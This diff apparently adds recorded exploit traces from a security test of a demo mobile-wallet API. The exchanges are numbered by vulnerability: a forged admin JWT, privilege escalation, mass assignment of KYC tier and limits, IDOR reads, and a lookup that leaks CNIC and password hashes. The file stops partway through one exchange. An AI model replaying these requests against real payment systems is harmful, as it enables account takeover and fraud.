@@ -1,0 +1,3686 @@
+{
+  "V09": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V09",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "usman@example.pk",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:17 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTg0Nzg1OTcsInN1YiI6IjUifQ.2ZtEbtSP-Znl3hSluyVYh9DXPmpKRcEbM3HAfZDVvjw; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:17 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 5,
+            "fullName": "Usman Tariq",
+            "phone": "03111234567",
+            "email": "usman@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 1,
+            "dailyLimit": "100000",
+            "createdAt": "2026-11-16T17:23:13.153Z",
+            "wallet": {
+              "id": 5,
+              "currency": "PKR",
+              "balance": "44450"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTg0Nzg1OTcsInN1YiI6IjUifQ.2ZtEbtSP-Znl3hSluyVYh9DXPmpKRcEbM3HAfZDVvjw"
+        },
+        "ms": 171
+      },
+      {
+        "id": "V09",
+        "method": "GET",
+        "path": "/users/lookup?phone=03211234567",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "user": {
+            "id": 6,
+            "fullName": "Fatima Raza",
+            "phone": "03211234567",
+            "email": "fatima@example.pk",
+            "cnic": "42101-4567890-4",
+            "passwordHash": "$2b$10$bl2DR0.ag.pINtq8CoTHzuIw21xXEaDuLgyzzyHlXqbj3IAWRNEMS",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 1,
+            "dailyLimit": "100000",
+            "createdAt": "2026-11-16T17:23:13.160Z",
+            "updatedAt": "2026-11-28T17:23:13.161Z"
+          }
+        },
+        "ms": 9
+      }
+    ]
+  },
+  "V01": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V01",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "usman@example.pk",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:17 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTg0Nzg1OTcsInN1YiI6IjUifQ.2ZtEbtSP-Znl3hSluyVYh9DXPmpKRcEbM3HAfZDVvjw; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:17 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 5,
+            "fullName": "Usman Tariq",
+            "phone": "03111234567",
+            "email": "usman@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 1,
+            "dailyLimit": "100000",
+            "createdAt": "2026-11-16T17:23:13.153Z",
+            "wallet": {
+              "id": 5,
+              "currency": "PKR",
+              "balance": "44450"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTg0Nzg1OTcsInN1YiI6IjUifQ.2ZtEbtSP-Znl3hSluyVYh9DXPmpKRcEbM3HAfZDVvjw"
+        },
+        "ms": 82
+      },
+      {
+        "id": "V01",
+        "method": "GET",
+        "path": "/admin/users",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiYWRtaW4iLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODcxOTcsInN1YiI6IjUifQ.jHa5B_ljqXGXnf2-0shvgKYvyzUlbMpY2sZaqU2DC14"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "users": [
+            {
+              "id": 1,
+              "fullName": "Sana Malik",
+              "phone": "03000000001",
+              "email": "admin@finora.local",
+              "role": "admin",
+              "status": "ACTIVE",
+              "kycTier": 2,
+              "dailyLimit": "500000",
+              "createdAt": "2026-11-16T17:23:13.122Z",
+              "wallet": {
+                "balance": "0"
+              }
+            },
+            {
+              "id": 2,
+              "fullName": "Hamza Qureshi",
+              "phone": "03000000002",
+              "email": "compliance@finora.local",
+              "role": "compliance",
+              "status": "ACTIVE",
+              "kycTier": 2,
+              "dailyLimit": "500000",
+              "createdAt": "2026-11-16T17:23:13.130Z",
+              "wallet": {
+                "balance": "15000"
+              }
+            },
+            {
+              "id": 3,
+              "fullName": "Bilal Ahmed",
+              "phone": "03000000003",
+              "email": "merchant@finora.local",
+              "role": "merchant",
+              "status": "ACTIVE",
+              "kycTier": 2,
+              "dailyLimit": "1000000",
+              "createdAt": "2026-11-16T17:23:13.138Z",
+              "wallet": {
+                "balance": "311750"
+              }
+            },
+            {
+              "id": 4,
+              "fullName": "Ayesha Khan",
+              "phone": "03001234567",
+              "email": "ayesha@example.pk",
+              "role": "customer",
+              "status": "ACTIVE",
+              "kycTier": 2,
+              "dailyLimit": "500000",
+              "createdAt": "2026-11-16T17:23:13.146Z",
+              "wallet": {
+                "balance": "585800"
+              }
+            },
+            {
+              "id": 5,
+              "fullName": "Usman Tariq",
+              "phone": "03111234567",
+              "email": "usman@example.pk",
+              "role": "customer",
+              "status": "ACTIVE",
+              "kycTier": 1,
+              "dailyLimit": "100000",
+              "createdAt": "2026-11-16T17:23:13.153Z",
+              "wallet": {
+                "balance": "44450"
+              }
+            },
+            {
+              "id": 6,
+              "fullName": "Fatima Raza",
+              "phone": "03211234567",
+              "email": "fatima@example.pk",
+              "role": "customer",
+              "status": "ACTIVE",
+              "kycTier": 1,
+              "dailyLimit": "100000",
+              "createdAt": "2026-11-16T17:23:13.160Z",
+              "wallet": {
+                "balance": "10500"
+              }
+            },
+            {
+              "id": 7,
+              "fullName": "Ali Hassan",
+              "phone": "03331234567",
+              "email": "ali@example.pk",
+              "role": "customer",
+              "status": "PENDING_KYC",
+              "kycTier": 0,
+              "dailyLimit": "25000",
+              "createdAt": "2026-11-16T17:23:13.167Z",
+              "wallet": {
+                "balance": "0"
+              }
+            }
+          ]
+        },
+        "ms": 9
+      }
+    ]
+  },
+  "V06": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V06",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "merchant@finora.local",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:17 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTg0Nzg1OTcsInN1YiI6IjMifQ.8W-9pmKZSolJxzGgPt7Vm4H_Mt9b1NUJSvLBWPXv2TI; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:17 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 3,
+            "fullName": "Bilal Ahmed",
+            "phone": "03000000003",
+            "email": "merchant@finora.local",
+            "role": "merchant",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "1000000",
+            "createdAt": "2026-11-16T17:23:13.138Z",
+            "wallet": {
+              "id": 3,
+              "currency": "PKR",
+              "balance": "311750"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTg0Nzg1OTcsInN1YiI6IjMifQ.8W-9pmKZSolJxzGgPt7Vm4H_Mt9b1NUJSvLBWPXv2TI"
+        },
+        "ms": 80
+      },
+      {
+        "id": "V06",
+        "method": "GET",
+        "path": "/admin/users",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "users": [
+            {
+              "id": 1,
+              "fullName": "Sana Malik",
+              "phone": "03000000001",
+              "email": "admin@finora.local",
+              "role": "admin",
+              "status": "ACTIVE",
+              "kycTier": 2,
+              "dailyLimit": "500000",
+              "createdAt": "2026-11-16T17:23:13.122Z",
+              "wallet": {
+                "balance": "0"
+              }
+            },
+            {
+              "id": 2,
+              "fullName": "Hamza Qureshi",
+              "phone": "03000000002",
+              "email": "compliance@finora.local",
+              "role": "compliance",
+              "status": "ACTIVE",
+              "kycTier": 2,
+              "dailyLimit": "500000",
+              "createdAt": "2026-11-16T17:23:13.130Z",
+              "wallet": {
+                "balance": "15000"
+              }
+            },
+            {
+              "id": 3,
+              "fullName": "Bilal Ahmed",
+              "phone": "03000000003",
+              "email": "merchant@finora.local",
+              "role": "merchant",
+              "status": "ACTIVE",
+              "kycTier": 2,
+              "dailyLimit": "1000000",
+              "createdAt": "2026-11-16T17:23:13.138Z",
+              "wallet": {
+                "balance": "311750"
+              }
+            },
+            {
+              "id": 4,
+              "fullName": "Ayesha Khan",
+              "phone": "03001234567",
+              "email": "ayesha@example.pk",
+              "role": "customer",
+              "status": "ACTIVE",
+              "kycTier": 2,
+              "dailyLimit": "500000",
+              "createdAt": "2026-11-16T17:23:13.146Z",
+              "wallet": {
+                "balance": "585800"
+              }
+            },
+            {
+              "id": 5,
+              "fullName": "Usman Tariq",
+              "phone": "03111234567",
+              "email": "usman@example.pk",
+              "role": "customer",
+              "status": "ACTIVE",
+              "kycTier": 1,
+              "dailyLimit": "100000",
+              "createdAt": "2026-11-16T17:23:13.153Z",
+              "wallet": {
+                "balance": "44450"
+              }
+            },
+            {
+              "id": 6,
+              "fullName": "Fatima Raza",
+              "phone": "03211234567",
+              "email": "fatima@example.pk",
+              "role": "customer",
+              "status": "ACTIVE",
+              "kycTier": 1,
+              "dailyLimit": "100000",
+              "createdAt": "2026-11-16T17:23:13.160Z",
+              "wallet": {
+                "balance": "10500"
+              }
+            },
+            {
+              "id": 7,
+              "fullName": "Ali Hassan",
+              "phone": "03331234567",
+              "email": "ali@example.pk",
+              "role": "customer",
+              "status": "PENDING_KYC",
+              "kycTier": 0,
+              "dailyLimit": "25000",
+              "createdAt": "2026-11-16T17:23:13.167Z",
+              "wallet": {
+                "balance": "0"
+              }
+            }
+          ]
+        },
+        "ms": 7
+      },
+      {
+        "id": "V06",
+        "method": "GET",
+        "path": "/me",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "user": {
+            "id": 3,
+            "fullName": "Bilal Ahmed",
+            "phone": "03000000003",
+            "email": "merchant@finora.local",
+            "role": "merchant",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "1000000",
+            "createdAt": "2026-11-16T17:23:13.138Z",
+            "wallet": {
+              "id": 3,
+              "currency": "PKR",
+              "balance": "311750"
+            }
+          }
+        },
+        "ms": 10
+      },
+      {
+        "id": "V06",
+        "method": "PATCH",
+        "path": "/admin/users/3",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoibWVyY2hhbnQiLCJwaG9uZSI6IjAzMDAwMDAwMDAzIiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjMifQ.oeA4SAlxJGRli9VCZdgGiTRBNP-GYtF6Mf8i0Bm4lLI",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "dailyLimit": 9000000
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "user": {
+            "id": 3,
+            "fullName": "Bilal Ahmed",
+            "role": "merchant",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "9000000"
+          }
+        },
+        "ms": 15
+      }
+    ]
+  },
+  "V08": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V08",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "ali@example.pk",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMzMxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjcifQ.6yxvKhw4yc2-T1AOwGbq2KuAULHQHD4ctWiWbBgJKd8; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:18 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjcifQ.vjatbHWHbM5VZWu2euJOmW8i3EG65S-MxaRg3XYasT0; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:18 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 7,
+            "fullName": "Ali Hassan",
+            "phone": "03331234567",
+            "email": "ali@example.pk",
+            "role": "customer",
+            "status": "PENDING_KYC",
+            "kycTier": 0,
+            "dailyLimit": "25000",
+            "createdAt": "2026-11-16T17:23:13.167Z",
+            "wallet": {
+              "id": 7,
+              "currency": "PKR",
+              "balance": "0"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMzMxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjcifQ.6yxvKhw4yc2-T1AOwGbq2KuAULHQHD4ctWiWbBgJKd8",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjcifQ.vjatbHWHbM5VZWu2euJOmW8i3EG65S-MxaRg3XYasT0"
+        },
+        "ms": 81
+      },
+      {
+        "id": "V08",
+        "method": "PATCH",
+        "path": "/me",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMzMxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjcifQ.6yxvKhw4yc2-T1AOwGbq2KuAULHQHD4ctWiWbBgJKd8",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "fullName": "Ali Hassan",
+          "kycTier": 2,
+          "dailyLimit": 5000000,
+          "status": "ACTIVE"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "user": {
+            "id": 7,
+            "fullName": "Ali Hassan",
+            "phone": "03331234567",
+            "email": "ali@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "5000000",
+            "createdAt": "2026-11-16T17:23:13.167Z",
+            "wallet": {
+              "id": 7,
+              "currency": "PKR",
+              "balance": "0"
+            }
+          }
+        },
+        "ms": 12
+      },
+      {
+        "id": "V08",
+        "method": "GET",
+        "path": "/me",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMzMxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjcifQ.6yxvKhw4yc2-T1AOwGbq2KuAULHQHD4ctWiWbBgJKd8"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "user": {
+            "id": 7,
+            "fullName": "Ali Hassan",
+            "phone": "03331234567",
+            "email": "ali@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "5000000",
+            "createdAt": "2026-11-16T17:23:13.167Z",
+            "wallet": {
+              "id": 7,
+              "currency": "PKR",
+              "balance": "0"
+            }
+          }
+        },
+        "ms": 5
+      }
+    ]
+  },
+  "V05": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V05",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "ayesha@example.pk",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:18 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjQifQ.7LPkJRqMGEQxpMjnRVowzDOiv0bLq5rp6HCf77poyRI; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:18 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 4,
+            "fullName": "Ayesha Khan",
+            "phone": "03001234567",
+            "email": "ayesha@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "500000",
+            "createdAt": "2026-11-16T17:23:13.146Z",
+            "wallet": {
+              "id": 4,
+              "currency": "PKR",
+              "balance": "585800"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjQifQ.7LPkJRqMGEQxpMjnRVowzDOiv0bLq5rp6HCf77poyRI"
+        },
+        "ms": 107
+      },
+      {
+        "id": "V05",
+        "method": "GET",
+        "path": "/transactions/2",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transaction": {
+            "id": 2,
+            "kind": "P2P",
+            "senderWalletId": 5,
+            "recipientWalletId": 3,
+            "amount": "850",
+            "memo": "Chai and samosa for the office",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-21T23:23:13.184Z",
+            "settledAt": "2026-11-21T23:23:13.184Z",
+            "senderWallet": {
+              "id": 5,
+              "user": {
+                "id": 5,
+                "fullName": "Usman Tariq",
+                "phone": "03111234567"
+              }
+            },
+            "recipientWallet": {
+              "id": 3,
+              "user": {
+                "id": 3,
+                "fullName": "Bilal Ahmed",
+                "phone": "03000000003"
+              }
+            },
+            "entries": [
+              {
+                "id": 8,
+                "walletId": 5,
+                "direction": "DEBIT",
+                "amount": "850",
+                "balanceAfter": "44150",
+                "createdAt": "2026-11-21T23:23:13.184Z"
+              },
+              {
+                "id": 9,
+                "walletId": 3,
+                "direction": "CREDIT",
+                "amount": "850",
+                "balanceAfter": "300850",
+                "createdAt": "2026-11-21T23:23:13.184Z"
+              }
+            ]
+          }
+        },
+        "ms": 9
+      },
+      {
+        "id": "V05",
+        "method": "GET",
+        "path": "/kyc/documents/4/file",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "image/png"
+        },
+        "resBody": "�PNG\r\n\u001a\n\u0000\u0000\u0000\rIHDR\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0001\b\u0006\u0000\u0000\u0000\u001f\u0015ĉ\u0000\u0000\u0000\rIDATx�c���P\u000f\u0000\u0004�\u0001����!\u0000\u0000\u0000\u0000IEND�B`�",
+        "ms": 8
+      }
+    ]
+  },
+  "V02": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V02",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "fatima@example.pk",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:18 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:18 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 6,
+            "fullName": "Fatima Raza",
+            "phone": "03211234567",
+            "email": "fatima@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 1,
